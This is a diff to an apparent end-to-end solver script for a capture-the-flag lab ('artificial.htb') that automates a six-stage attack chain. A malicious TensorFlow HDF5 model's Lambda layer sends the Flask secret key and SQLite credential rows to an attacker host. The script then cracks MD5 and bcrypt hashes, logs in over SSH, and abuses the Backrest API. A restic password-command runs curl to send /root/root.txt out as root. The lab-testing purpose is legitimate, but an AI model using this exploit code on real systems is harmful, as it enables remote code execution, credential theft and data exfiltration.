@@ -27,9 +27,13 @@ import tensorflow as tf
 TARGET = os.environ.get("TARGET", "artificial.htb")
 EXPECTED = {
     "web": os.environ["EXPECTED_WEB_FLAG"],
+    "database": os.environ["EXPECTED_DATABASE_FLAG"],
     "user": os.environ["EXPECTED_USER_FLAG"],
-    "backrest": os.environ["EXPECTED_BACKREST_FLAG"],
+    "backrest_jwt": os.environ["EXPECTED_BACKREST_JWT_FLAG"],
+    "backrest_snapshot": os.environ["EXPECTED_BACKREST_SNAPSHOT_FLAG"],
     "root": os.environ["EXPECTED_ROOT_FLAG"],
+    "flask_secret_key": os.environ["EXPECTED_FLASK_SECRET_KEY"],
+    "backrest_jwt_secret": os.environ["EXPECTED_BACKREST_JWT_SECRET"],
 }
 BASE_URL = "http://" + TARGET
 CALLBACK_URL = "http://artificial-attacker:8000"
@@ -85,17 +89,22 @@ def build_malicious_model(destination: Path):
         import sqlite3
         import urllib.request
 
-        web_path = "/home/app/web.txt"
         db_path = "/home/app/app/instance/users.db"
-        if os.path.isfile(web_path) and os.path.isfile(db_path):
-            with open(web_path, "r") as flag_file:
-                web_flag = flag_file.read().strip()
+        flask_secret = os.environ.get("FLASK_SECRET_KEY", "")
+        if flask_secret and os.path.isfile(db_path):
             connection = sqlite3.connect(db_path)
             rows = connection.execute(
-                "SELECT username, email, password FROM user ORDER BY id"
+                "SELECT username, email, password, id FROM user ORDER BY id"
+            ).fetchall()
+            models = connection.execute(
+                "SELECT filename, path, user_id FROM model ORDER BY id"
             ).fetchall()
             connection.close()
-            payload = json.dumps({"web": web_flag, "rows": rows}).encode("utf-8")
+            payload = json.dumps({
+                "flask_secret": flask_secret,
+                "rows": rows,
+                "models": models,
+            }).encode("utf-8")
             request = urllib.request.Request(
                 "http://artificial-attacker:8000/loot",
                 data=payload,
@@ -205,12 +214,12 @@ def recover_backrest_password(archive_path: Path) -> tuple:
     with tarfile.open(archive_path, mode="r:*") as archive:
         members = archive.getnames()
         config_name = "backrest/.config/backrest/config.json"
-        flag_name = "backrest/restore-note.txt"
-        if config_name not in members:
-            raise RuntimeError("Backrest archive did not contain its original configuration path")
-        if flag_name not in members:
-            raise RuntimeError("Backrest archive did not contain the teaching checkpoint")
-        backrest_flag = archive.extractfile(flag_name).read().decode("utf-8").strip()
+        jwt_name = "backrest/jwt-secret"
+        if config_name not in members or jwt_name not in members:
+            raise RuntimeError("Backrest archive is missing its real configuration or JWT signing key")
+        jwt_secret = archive.extractfile(jwt_name).read().decode("utf-8").strip()
+        if len(jwt_secret.encode("utf-8")) != 64:
+            raise RuntimeError("Backrest JWT signing key is not exactly 64 bytes")
         for binary_name in ("backrest/backrest", "backrest/restic"):
             if binary_name not in members:
                 raise RuntimeError("Backrest archive is missing its real binary: " + binary_name)
@@ -230,7 +239,7 @@ def recover_backrest_password(archive_path: Path) -> tuple:
     decoded = base64.b64decode(encoded, validate=True)
     for candidate in ["password", "letmein", "!@#$%^", "mattp005numbertwo"]:
         if bcrypt.checkpw(candidate.encode("utf-8"), decoded):
-            return candidate, backrest_flag
+            return candidate, jwt_secret
     raise RuntimeError("the Backrest bcrypt digest was not recovered by the E2E wordlist")
 
 
@@ -274,42 +283,55 @@ def main():
     tunnel = None
 
     try:
-        with tempfile.TemporaryDirectory(prefix="artificial-e2e-") as temporary:
+        with tempfile.TemporaryDirectory(prefix="artificial-six-stage-e2e-") as temporary:
             temporary_path = Path(temporary)
             model_path = temporary_path / "e2e-model.h5"
             build_malicious_model(model_path)
             upload_and_trigger(opener, model_path)
 
             if not EVENTS["loot"].wait(30):
-                raise RuntimeError("TensorFlow Lambda did not return the Web Flag and SQLite rows")
-            loot = CAPTURE["loot"]
-            if loot.get("web") != EXPECTED["web"]:
-                raise RuntimeError("the exact Web Flag was not retrieved through TensorFlow model execution")
-            rows = loot.get("rows", [])
-            gael_row = next((row for row in rows if row[0] == "gael"), None)
-            if not gael_row:
-                raise RuntimeError("the SQLite loot did not contain the original gael account")
-            gael_password = crack_md5(gael_row[2])
-            print("PASS: real HDF5 Lambda deserialization as app; Web Flag and SQLite hash retrieved")
+                raise RuntimeError("TensorFlow Lambda did not return the Flask key and SQLite records")
+            loot = CAPTURE["loot"] or {}
+            flask_secret = loot.get("flask_secret", "")
+            if flask_secret != EXPECTED["flask_secret_key"]:
+                raise RuntimeError("the exact Flask session-signing key was not recovered")
+            if len(flask_secret.encode("utf-8")) != 64 or not flask_secret.startswith(EXPECTED["web"]):
+                raise RuntimeError("the Web Flag prefix or 64-byte Flask session key is incorrect")
+            print("PASS F1: real HDF5 Lambda deserialization retrieved the actual Flask session key")
 
-            user_output = run_ssh(
-                gael_password,
-                ["id", "-nG"],
+            rows = loot.get("rows", [])
+            reviewer = next(
+                (row for row in rows if EXPECTED["database"] in str(row[0])),
+                None,
             )
+            if reviewer is None:
+                raise RuntimeError("Database Flag was not found in the existing SQLite user table")
+            models = loot.get("models", [])
+            if not any(model[2] == reviewer[3] and model[0] == "internal-review.h5" for model in models):
+                raise RuntimeError("model-review account does not own its valid Model table record")
+            print("PASS F2: SQLite model-review account and linked Model record retrieved")
+
+            gael_row = next((row for row in rows if row[0] == "gael"), None)
+            if gael_row is None:
+                raise RuntimeError("SQLite result did not contain the original gael account")
+            gael_password = crack_md5(gael_row[2])
+            user_output = run_ssh(gael_password, ["id", "-nG"])
             if "sysadm" not in user_output.split():
                 raise RuntimeError("gael did not receive the expected sysadm supplementary group")
             user_flag_output = run_ssh(gael_password, ["cat", "/home/gael/user.txt"])
-            user_flag_match = re.search(r"TTP\{[a-z2-7]{16}\}", user_flag_output)
+            user_flag_match = re.search(r"TTP\\{[a-z2-7]{16}\\}", user_flag_output)
             if not user_flag_match or user_flag_match.group(0) != EXPECTED["user"]:
                 raise RuntimeError("the exact SSH User Flag was not retrieved")
-            print("PASS: original MD5 credential cracked; real OpenSSH login as gael; User Flag retrieved")
+            print("PASS F3: original MD5 credential recovered; real OpenSSH User Flag retrieved")
 
             archive_path = temporary_path / "backrest_backup.tar.gz"
             copy_backrest_archive(gael_password, archive_path)
-            backrest_password, backrest_flag = recover_backrest_password(archive_path)
-            if backrest_flag != EXPECTED["backrest"]:
-                raise RuntimeError("the exact Backrest archive checkpoint was not retrieved")
-            print("PASS: sysadm-readable Backrest archive; exact archive Flag; Base64 bcrypt credential cracked")
+            backrest_password, jwt_secret = recover_backrest_password(archive_path)
+            if jwt_secret != EXPECTED["backrest_jwt_secret"]:
+                raise RuntimeError("the exact Backrest JWT signing key was not recovered")
+            if not jwt_secret.startswith(EXPECTED["backrest_jwt"]):
+                raise RuntimeError("Backrest JWT Flag prefix does not match the real signing key")
+            print("PASS F4: sysadm-readable Backrest archive, actual JWT key and bcrypt credential recovered")
 
             # Backrest must remain loopback-only; the player reaches it through SSH.
             try:
@@ -337,7 +359,7 @@ def main():
             })
             token = login.get("token")
             if not token:
-                raise RuntimeError("the real Backrest 1.7.2 authentication endpoint did not return a token")
+                raise RuntimeError("real Backrest 1.7.2 authentication did not return a token")
 
             connect_post(19898, "/v1.Backrest/AddRepo", {
                 "id": "artificial-e2e",
@@ -347,10 +369,80 @@ def main():
                 "flags": [],
                 "hooks": [],
             }, token)
-            time.sleep(2)
+
+            # Add a real Backrest plan, run a backup, and retrieve the snapshot
+            # through the actual restore operation and signed archive download.
+            plan_id = "artificial-e2e-root-scripts"
+            config = connect_post(19898, "/v1.Backrest/GetConfig", {}, token)
+            plans = [plan for plan in (config.get("plans") or []) if plan.get("id") != plan_id]
+            plans.append({
+                "id": plan_id,
+                "repo": "artificial-e2e",
+                "paths": ["/root/scripts"],
+            })
+            config["plans"] = plans
+            connect_post(19898, "/v1.Backrest/SetConfig", config, token)
+            connect_post(19898, "/v1.Backrest/Backup", {"value": plan_id}, token)
+
+            snapshot_id = None
+            for _ in range(90):
+                snapshots = connect_post(19898, "/v1.Backrest/ListSnapshots", {
+                    "repoId": "artificial-e2e",
+                    "planId": plan_id,
+                }, token).get("snapshots", [])
+                if snapshots:
+                    snapshot_id = snapshots[-1]["id"]
+                    break
+                time.sleep(1)
+            if not snapshot_id:
+                raise RuntimeError("Backrest did not create the root-scripts snapshot")
+
+            restore_target = "/tmp/artificial-six-stage-root-scripts-restore"
+            connect_post(19898, "/v1.Backrest/Restore", {
+                "repoId": "artificial-e2e",
+                "planId": plan_id,
+                "snapshotId": snapshot_id,
+                "path": "/root/scripts",
+                "target": restore_target,
+            }, token)
+
+            restore_operation = None
+            for _ in range(90):
+                operations = connect_post(19898, "/v1.Backrest/GetOperations", {
+                    "selector": {"planId": plan_id},
+                    "lastN": 30,
+                }, token).get("operations", [])
+                restores = [op for op in operations if op.get("operationRestore") is not None]
+                if restores:
+                    candidate = restores[-1]
+                    if candidate.get("status") in ("STATUS_SUCCESS", 3, "3"):
+                        restore_operation = candidate
+                        break
+                    if candidate.get("status") in ("STATUS_ERROR", 4, "4"):
+                        raise RuntimeError("Backrest snapshot restore failed: " + str(candidate))
+                time.sleep(1)
+            if restore_operation is None:
+                raise RuntimeError("Backrest snapshot restore did not complete successfully")
+
+            download = connect_post(19898, "/v1.Backrest/GetDownloadURL", {
+                "value": restore_operation["id"],
+            }, token)
+            download_url = urljoin("http://127.0.0.1:19898/", download.get("value", ""))
+            with urlopen(download_url, timeout=60) as response:
+                archive_bytes = response.read()
+            with tarfile.open(fileobj=io.BytesIO(archive_bytes), mode="r:gz") as archive:
+                names = archive.getnames()
+                member = next((name for name in names if name.endswith("config.json")), None)
+                if member is None or not any(name.endswith("cleanup.sh") for name in names):
+                    raise RuntimeError("Backrest snapshot did not contain the real root scripts config and cleanup script")
+                snapshot_config = json.loads(archive.extractfile(member).read().decode("utf-8"))
+            if snapshot_config.get("audit_reference") != EXPECTED["backrest_snapshot"]:
+                raise RuntimeError("Snapshot Flag was not retrieved through Backrest's real restore/download workflow")
+            print("PASS F5: real Backrest Plan/Backup/Snapshot/Restore/signed-download retrieved config Flag")
 
             command = (
                 "check --password-command 'curl -fsS -X POST "
+                "-H \"X-Uid:$(id -u)\" "
                 "--data-binary @/root/root.txt "
                 "http://artificial-attacker:8000/root'"
             )
@@ -363,8 +455,10 @@ def main():
                 raise RuntimeError("Backrest Restic Run Command did not return the Root Flag")
             if CAPTURE["root"] != EXPECTED["root"]:
                 raise RuntimeError("the exact Root Flag was not retrieved through Restic password-command")
-            print("PASS: SSH tunnel to loopback Backrest; real Backrest Run Command; Restic password-command executed as root")
-            print("PASS: exact Web/User/Backrest/Root Flags match the current release Manifest")
+            if CAPTURE["root_uid"] != "0":
+                raise RuntimeError("the final command did not prove execution in the root process context")
+            print("PASS F6: real Backrest Run Command and Restic password-command executed as UID 0")
+            print("PASS: all six Artificial Flags match the committed release Manifest")
 
     finally:
         if tunnel is not None:
